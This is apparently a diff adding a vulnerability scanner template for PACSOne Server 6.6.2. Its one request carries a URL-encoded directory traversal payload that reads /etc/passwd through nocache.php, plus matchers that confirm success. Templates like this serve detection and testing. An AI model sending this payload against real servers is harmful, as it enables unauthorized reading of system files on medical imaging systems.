@@ -1,0 +1,22 @@
+id: pacsone-server-lfi
+info:
+  name: PACSOne Server 6.6.2 - Local File Inclusion
+  severity: high
+  tags:
+  - pacsone
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/pacsone/nocache.php?path=..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2f.%2fzpx%2f..%2fpasswd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - root:[x*]:0:0
+  - type: status
+    status:
+    - 200
